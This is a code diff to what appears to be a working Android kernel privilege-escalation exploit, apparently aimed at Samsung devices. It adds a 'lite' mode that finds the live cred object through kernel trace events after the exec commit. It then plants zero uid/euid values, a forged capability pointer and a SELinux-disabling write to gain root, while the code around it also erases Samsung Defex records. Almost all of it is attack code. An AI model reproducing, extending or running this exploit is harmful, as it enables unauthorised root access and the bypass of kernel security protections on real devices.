@@ -101,6 +101,7 @@
 #define PLANT_VAL     3   /* [target] = g_plant_val (CVE_PLant_VALUE) */
 static unsigned long long g_plant_val;
 static unsigned long long g_plant_val2;  /* node rb_right (target+8) */
+static int g_lite;  /* lite: resume first, plant into the committed cred */
 static unsigned long long g_plant_val3;  /* node rb_left  (target+0x10) */
 static int g_plant_has_val2, g_plant_has_val3;
 
@@ -2869,6 +2870,48 @@ static unsigned long long evict_leak(struct evict *ev, unsigned char *raw,
     return R;
 }
 
+/*
+ * [lite] KDP copies the committed cred into cred_jar_ro at commit time and
+ * frees the bprm cred, so the pre-resume leak R is stale by the time the
+ * delayed plants run.  The trace window armed across the detach catches the
+ * commit-time allocation: the last cred-cache alloc for the exec thread is
+ * the object the task actually uses.  The call site is not filtered, since
+ * KDP's copy does not come from the calibrated prepare_creds site.
+ */
+static unsigned long long lite_releak_cred(struct evict *ev,
+                                           unsigned char *raw, struct ev *evs)
+{
+    unsigned long long R2 = 0;
+    int matches = 0;
+
+    for (int pass = 0; pass < 2 && !matches; pass++) {
+        for (int cpu = 0; cpu < 8; cpu++) {
+            long n;
+            int c;
+
+            if (pass == 0 && cpu != g_cpu)
+                continue;
+            if (pass == 1 && cpu == g_cpu)
+                continue;
+            n = read_cpu(cpu, raw, 48u << 20);
+            c = n > 0 ? parse_events(raw, (size_t)n, evs, 400000) : 0;
+            for (int i = 0; i < c; i++) {
+                if (evs[i].type != EV_KMEM_CACHE_ALLOC ||
+                    evs[i].pid != ev->etid ||
+                    evs[i].req != CRED_REQ || evs[i].alloc != CRED_ALLOC)
+                    continue;
+                logf("[lite] commit cred alloc cpu=%d ptr=%#llx site=%#llx\n",
+                     cpu, evs[i].ptr, evs[i].site);
+                R2 = evs[i].ptr;
+                matches++;
+            }
+        }
+    }
+    logf("[lite] post-resume releak: %d alloc(s), live cred %#llx\n",
+         matches, R2);
+    return R2;
+}
+
 static int evict_release(struct evict *ev)
 {
     if (ev->attached) {
@@ -3432,8 +3475,12 @@ static int cve98260_worker_main(int argc, char **argv)
             return st == 0 ? 0 : 1;
         }
     }
-    if (argc > 1 && !strcmp(argv[1], "plantabort"))
+    if (argc > 1 && ! strcmp(argv[1], "plantabort"))
         g_plant_abort = 1;
+    if (argc > 1 && !strcmp(argv[1], "lite"))
+        g_lite = 1;
+    if (getenv("CVE_LITE"))
+        g_lite = 1;
     if (argc > 1 && !strcmp(argv[1], "shell"))
         shell_mode = 1;
     if (argc > 1 && !strcmp(argv[1], "leak"))
@@ -3524,7 +3571,7 @@ static int cve98260_worker_main(int argc, char **argv)
 
     pid_t C = -1;
     int go_fd = -1, st_fd = -1;
-    unsigned long long R = 0;
+    unsigned long long R = 0, R2;
 
     if (a55_ksu) {
         /*
@@ -3603,7 +3650,7 @@ static int cve98260_worker_main(int argc, char **argv)
 
         memset(&r, 0, sizeof(r));
         memset(&rep, 0, sizeof(rep));
-        r.ok = getenv("CVE_PLANT_SKIP") || getenv("CVE_SKIP_SELINUX");
+        r.ok = g_lite || getenv("CVE_PLANT_SKIP") || getenv("CVE_SKIP_SELINUX");
         for (a = 0; a < 6 && !r.ok; a++) {
             int enforce;
 
@@ -3638,7 +3685,7 @@ static int cve98260_worker_main(int argc, char **argv)
         }
 
         memset(&r, 0, sizeof(r));
-        r.ok = getenv("CVE_PLANT_SKIP") || getenv("CVE_SKIP_CAP");
+        r.ok = g_lite || getenv("CVE_PLANT_SKIP") || getenv("CVE_SKIP_CAP");
         for (a = 0; a < 6 && !r.ok; a++) {
             logf("[+] cap plant attempt %d/6\n", a + 1);
             run_plant(R + CRED_CAP_EFFECTIVE, PLANT_PTR, 2, &r, raw, evs);
@@ -3666,7 +3713,7 @@ static int cve98260_worker_main(int argc, char **argv)
          * setfsuid(0)/setfsgid(0), eliminating the second cred write.
          */
         memset(&r, 0, sizeof(r));
-        if (getenv("CVE_PLANT_SKIP") || getenv("CVE_SKIP_LOADER")) {
+        if (g_lite || getenv("CVE_PLANT_SKIP") || getenv("CVE_SKIP_LOADER")) {
             r.ok = 1;
             logf("[+] loader plant skipped\n");
         } else {
@@ -3680,27 +3727,30 @@ static int cve98260_worker_main(int argc, char **argv)
                 park_forever("no loader uid/gid plant");
         }
 
-        if (a55_evict && !getenv("CVE_PLANT_SKIP") &&
-            !getenv("CVE_SKIP_EUID")) {
-            /*
-             * KDP copies the complete struct cred into cred_jar_ro at
-             * commit time, so euid must be zero as well; zeroing uid alone
-             * leaves the effective uid at 2000 when setuid() is denied by
-             * SELinux policy.
-             */
-            if (evict_plant_target(
-                    R + CRED_EUID_OFF,
-                    getenv("CVE_PLANT_VALUE") ? PLANT_VAL : PLANT_ZERO, 4,
-                    raw, evs, "euid", 6))
-                logf("[!] evict: euid/egid plant never landed; "
-                     "releasing anyway\n");
+        if (a55_evict) {
+            if (!g_lite && !getenv("CVE_PLANT_SKIP") &&
+                !getenv("CVE_SKIP_EUID")) {
+                /*
+                 * KDP copies the complete struct cred into cred_jar_ro at
+                 * commit time, so euid must be zero as well; zeroing uid
+                 * alone leaves the effective uid at 2000 when setuid() is
+                 * denied by SELinux policy.  In lite mode the plant runs
+                 * after the release, against the committed cred.
+                 */
+                if (evict_plant_target(
+                        R + CRED_EUID_OFF,
+                        getenv("CVE_PLANT_VALUE") ? PLANT_VAL : PLANT_ZERO,
+                        4, raw, evs, "euid", 6))
+                    logf("[!] evict: euid/egid plant never landed; "
+                         "releasing anyway\n");
+            }
             /*
              * Samsung Defex PED records the pre-exec creds (uid 2000) for
              * this tgid in creds_fast_hash[].  Erase the record while the
              * exec thread is still blocked in de_thread(); the check then
              * takes the no-record path and whitelists the new root cred.
              */
-            if (!getenv("CVE_DEFEX_SKIP") &&
+            if (!g_lite && !getenv("CVE_DEFEX_SKIP") &&
                 cve98260_active_profile->defex_creds_fast_hash &&
                 C > 0 && C <= 32768) {
                 unsigned long long slot =
@@ -3726,6 +3776,8 @@ static int cve98260_worker_main(int argc, char **argv)
                 return 0;
             }
             logf("[+] evict: releasing child (detach)\n");
+            if (g_lite)
+                trace_start(); /* span the resume: catch the commit cred */
             if (evict_release(&ev)) {
                 logf("[-] evict: release failed\n");
                 if (g_held)
@@ -3745,6 +3797,49 @@ static int cve98260_worker_main(int argc, char **argv)
                 else
                     logf("[+] evict: exec hello\n");
             }
+        }
+
+        R2 = R;
+        if (g_lite) {
+            /*
+             * [lite] The December kernel freezes only when a plant write
+             * hits the not-yet-committed bprm cred, so the whole plant
+             * sequence runs after the release.  KDP copies the cred into
+             * cred_jar_ro at commit and frees the bprm object, which makes
+             * the pre-resume leak stale: re-derive the live cred from the
+             * trace window that spanned the resume and plant into that.
+             */
+            struct plant_res lr;
+            int la;
+
+            trace_stop();
+            R2 = lite_releak_cred(&ev, raw, evs);
+            if (!R2) {
+                R2 = R;
+                logf("[lite] no commit-time cred alloc seen; keeping R\n");
+            }
+            logf("[lite] cred committed; running delayed plants\n");
+            memset(&lr, 0, sizeof(lr));
+            for (la = 0; la < 6 && !lr.ok; la++) {
+                logf("[lite] selinux plant attempt %d/6\n", la + 1);
+                run_plant(0, PLANT_SELINUX, 1, &lr, raw, evs);
+            }
+            memset(&lr, 0, sizeof(lr));
+            for (la = 0; la < 6 && !lr.ok; la++) {
+                logf("[lite] cap plant attempt %d/6\n", la + 1);
+                run_plant(R2 + CRED_CAP_EFFECTIVE, PLANT_PTR, 2, &lr, raw, evs);
+            }
+            memset(&lr, 0, sizeof(lr));
+            for (la = 0; la < 6 && !lr.ok; la++) {
+                logf("[lite] uid/gid plant attempt %d/6\n", la + 1);
+                run_plant(R2 + CRED_UID_OFF, PLANT_ZERO, 3, &lr, raw, evs);
+            }
+            memset(&lr, 0, sizeof(lr));
+            for (la = 0; la < 6 && !lr.ok; la++) {
+                logf("[lite] euid plant attempt %d/6\n", la + 1);
+                run_plant(R2 + CRED_EUID_OFF, PLANT_ZERO, 4, &lr, raw, evs);
+            }
+            logf("[lite] delayed plants done\n");
         }
 
         if (write(go_fd, "A", 1) != 1)
